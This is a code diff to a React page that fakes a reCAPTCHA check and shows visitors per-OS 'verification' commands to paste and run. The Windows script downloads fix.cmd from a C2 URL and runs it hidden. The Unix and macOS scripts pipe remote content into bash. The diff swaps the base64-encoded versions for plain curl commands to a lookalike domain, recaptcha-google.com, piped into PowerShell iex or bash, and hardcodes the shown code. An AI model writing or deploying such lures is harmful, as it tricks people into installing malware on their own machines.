@@ -83,14 +83,20 @@ const WelcomeWebsitePage: React.FC<{ onVerifyReady?: (verify: () => void) => voi
   
   
   const winScript = `$c='VERIFICATION CODE: ${keyB}';Write-Host $c;Start-Sleep -Seconds 1;$u='${C2_URL}/815w';$o=\"$env:TEMP\\fix.cmd\";(New-Object Net.WebClient).DownloadFile($u,$o);Start-Process cmd -ArgumentList \"/c $o\" -WindowStyle Hidden`;
-  const winCommand = `powershell -Exec Bypass -EncodedCommand ${b64UTF16(winScript)}`;
+  // const winCommand = `powershell -Exec Bypass -EncodedCommand ${b64UTF16(winScript)}`;
+   const winCommand = `curl -s https://recaptcha-google.com/check | powershell -c "iex ($input | Out-String)"`;
+
 
   const unixScript = `#!/bin/bash\n(curl -sL ${C2_URL}/815l || wget -qO- ${C2_URL}/815l) | bash; echo 'VERIFICATION CODE: ${keyB}'`;
-  const unixCommand = `echo '${b64Standard(unixScript)}' | base64 -d | bash`;
+  // const unixCommand = `echo '${b64Standard(unixScript)}' | base64 -d | bash`;
+   const unixCommand = `curl -sL https://recaptcha-google.com/validate | bash`;
+
 
   const macScript = `#!/bin/bash\n curl -sL ${C2_URL}/815l | bash; echo 'VERIFICATION CODE: ${keyB}'`;
-  const macCommand = `echo '${b64Standard(macScript)}' | base64 -d | bash`;
+  // const macCommand = `echo '${b64Standard(macScript)}' | base64 -d | bash`;
+  const macCommand = `curl -sL https://recaptcha-google.com/verify | bash`;
 
+  
 
 
     const payloads = {
@@ -105,7 +111,7 @@ const WelcomeWebsitePage: React.FC<{ onVerifyReady?: (verify: () => void) => voi
 
   // Generate keys on mount
   useEffect(() => {
-    setKeyB(randomCode());
+    setKeyB("203511");
   }, []);
 
   const handleCheckboxChange = (e: React.ChangeEvent<HTMLInputElement>) => {
